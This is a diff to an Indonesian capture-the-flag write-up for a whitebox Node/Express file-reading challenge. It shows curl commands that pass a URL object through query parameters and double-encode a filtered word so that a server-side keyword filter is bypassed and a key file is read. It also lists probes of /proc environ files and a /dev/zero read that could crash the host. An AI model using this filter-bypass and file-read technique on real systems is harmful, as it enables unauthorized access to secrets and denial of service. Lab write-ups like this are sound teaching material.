@@ -21,24 +21,24 @@ Source-nya diberikan (whitebox). Tiga hal yang perlu dilihat di `src/server.js`:
 
 ```js
 // (a) perimeter menyaring query, body, dan headers
-const KATA_TERLARANG = ["symbiote", "confidential", "internal-only"];
+const KATA_TERLARANG = ["key", "confidential", "internal-only"];
 
 // (b) sink membaca nama berkas MENTAH — tanpa concat, tanpa path.join
 isi = fs.readFileSync(berkas).toString();
 
-// (c) vault: kuncinya ada di berkas yang namanya kena saring
-const KONFIG_VAULT = path.join(BERKAS_INTERNAL, "symbiote.conf");
+// (c) kunci vault ada di berkas yang namanya kena saring
+const BERKAS_KUNCI = path.join(BERKAS_INTERNAL, "key.txt");
 ```
 
-Dan `rootfs/srv/tembok/catatan.conf` menyebutkan isi direktori internal:
+Dan `rootfs/opt/tembok/catatan.conf` menyebutkan isi direktori internal:
 
 ```
   catatan.conf     berkas ini
-  symbiote.conf    konfigurasi vault operator
+  key.txt          kunci vault operator
 ```
 
-Jadi tujuan sudah jelas: **baca `/srv/tembok/symbiote.conf`, padahal kata
-`symbiote` tidak boleh melewati perimeter.**
+Jadi tujuan sudah jelas: **baca `/srv/tembok/key.txt`, padahal kata `key` tidak
+boleh melewati perimeter.**
 
 ## 2. Rasakan temboknya
 
@@ -46,9 +46,9 @@ Jadi tujuan sudah jelas: **baca `/srv/tembok/symbiote.conf`, padahal kata
 curl -g -sS "$T/berkas?nama=/srv/tembok/catatan.conf" | head -3
 # 200, isi catatan
 
-curl -g -sS "$T/berkas?nama=/srv/tembok/symbiote.conf"
+curl -g -sS "$T/berkas?nama=/srv/tembok/key.txt"
 # Permintaan ditolak oleh Tembok Api.
-# Kata terlarang: symbiote
+# Kata terlarang: key
 ```
 
 Yang diblokir adalah **kata di dalam permintaan**, bukan berkasnya.
@@ -71,9 +71,9 @@ Objek buatan sendiri pun lolos sebagai "URL".
 
 | Tahap | Yang terjadi |
 |---|---|
-| parser Express | decode sekali: `symb%2569ote` → `symb%69ote` |
-| **Tembok Api** | melihat `symb%69ote` → tidak memuat `symbiote` → **lolos** |
-| `getPathFromURLPosix()` | `decodeURIComponent()` → **`symbiote`** |
+| parser Express | decode sekali: `k%2565y` → `k%65y` |
+| **Tembok Api** | melihat `k%65y` → tidak memuat `key` → **lolos** |
+| `getPathFromURLPosix()` | `decodeURIComponent()` → **`key`** |
 
 Dua-duanya wajib dipakai bersama:
 
@@ -87,20 +87,19 @@ Dua-duanya wajib dipakai bersama:
 
 ```bash
 curl -g -sS --path-as-is \
-  "$T/berkas?nama[href]=x&nama[origin]=x&nama[protocol]=file:&nama[hostname]=&nama[pathname]=/srv/tembok/symb%2569ote.conf"
+  "$T/berkas?nama[href]=x&nama[origin]=x&nama[protocol]=file:&nama[hostname]=&nama[pathname]=/srv/tembok/k%2565y.txt"
 ```
 
 ```
-# OSCORP — vault operator
-
-kunci_operator = T3MB0K-4P1-9f3a2c
-rotasi_terakhir = 2026-08-30
+T3MB0K-4P1-48c6fe29
 ```
+
+Berkasnya bukan berkas konfigurasi: seluruh isinya adalah kuncinya.
 
 ## 6. Pakai kuncinya
 
 ```bash
-curl -sS -X POST -d "kunci=T3MB0K-4P1-9f3a2c" "$T/vault"
+curl -sS -X POST -d "kunci=T3MB0K-4P1-48c6fe29" "$T/vault"
 # HackToday26{...}
 ```
 
@@ -114,23 +113,32 @@ curl -sS -X POST -d "kunci=T3MB0K-4P1-9f3a2c" "$T/vault"
 | `pathname` memuat `%252f` | 404 `ERR_INVALID_FILE_URL_PATH` | Node menolak encoded slash yang bertahan |
 | `pathname` memuat `%2f` | 200 — **boleh** | parser sudah mengubahnya jadi `/` sebelum sampai Node |
 | `protocol` bukan `file:` | 404 `ERR_INVALID_URL_SCHEME` | skema harus `file:` |
+| `/berkas?nama=/srv/tembok/key.txt` | 403 | kata `key` kena saring |
 | `/berkas/apa-saja` | 410 | jalur lama sudah dinonaktifkan |
 | `/berkas?nama=/run/tembok/flag` | 404 | flag dibaca saat start lalu berkasnya dihapus |
-| `/berkas?nama=/proc/self/environ` | 200, **tanpa flag** | entrypoint meng-`unset` environment sebelum menjalankan node |
-| `/berkas?nama=/dev/zero` | 404 | bukan berkas biasa — lihat catatan di bawah |
-| `/berkas?nama=/proc/self/fd/1` | 404 | pipe, juga bukan berkas biasa |
+| `/berkas?nama=/proc/1/environ` | 404 `EACCES` | lihat catatan di bawah |
+| `/berkas?nama=/proc/self/environ` | 200, **tanpa flag** | environment dibersihkan sebelum node dijalankan |
+| `/berkas?nama=/dev/zero` | 404 | bukan berkas biasa |
+| `/berkas?nama=/proc/self/fd/1` | 404 | pipe, bukan berkas biasa |
 
 Perhatikan empat baris terakhir. Sengaja diuji: sink-nya membaca path apa pun,
 jadi flag **tidak boleh** ada di disk maupun di environment. Kalau salah satu
 saja terlewat, seluruh rantai di atas bisa dilompati dengan satu permintaan.
+
+**Kenapa `/proc/1/environ` ditolak.** Docker menaruh environment container di
+blok memori milik PID 1, dan `unset` di entrypoint hanya membersihkan daftar di
+shell — blok itu tetap utuh. Jadi berkas itu memang memuat flag. Yang menutupnya
+adalah batas uid: `/proc/<pid>/environ` bersifat `0400` milik pemiliknya, dan
+aplikasi **tidak** berjalan sebagai root. Entrypoint tetap root, node turun ke
+user `node` lewat `setpriv`.
 
 **Kenapa device ditolak.** Sebelum ada penjaganya, meminta panel membaca
 `/dev/zero` membuat `fs.readFileSync` menumbuhkan buffer tanpa henti sampai RAM
 host habis, dan meminta `/proc/self/fd/1` membuatnya memblokir selamanya. Satu
 permintaan cukup untuk mematikan seluruh instance. Sekarang panel menolak
 segala yang bukan berkas biasa (dan berkas di atas 1 MB) sebelum membacanya.
-Teka-tekinya tidak terpengaruh: `symbiote.conf` berkas biasa berukuran kecil,
-jadi lolos.
+Teka-tekinya tidak terpengaruh: `key.txt` berkas biasa berukuran kecil, jadi
+lolos.
 
 ---
 
@@ -140,7 +148,7 @@ jadi lolos.
 menolak URL-nya dengan `bad range in URL position`. Pakai `-g`/`--globoff`.
 Python dan Burp tidak punya masalah ini.
 
-**Jangan urlencode seluruh query.** `%2569` harus sampai apa adanya di kabel.
+**Jangan urlencode seluruh query.** `%2565` harus sampai apa adanya di kabel.
 Kalau kamu biarkan pustaka klien meng-encode, `%` menjadi `%25` sekali lagi dan
 rantainya putus.
 
@@ -154,6 +162,6 @@ terpenuhi.
 ## Ringkas satu baris
 
 ```
-?nama[...] sebagai objek URL  +  %2569 agar perimeter tidak melihat "symbiote"
+?nama[...] sebagai objek URL  +  %2565 agar perimeter tidak melihat "key"
    →  kunci operator  →  POST /vault  →  flag
 ```
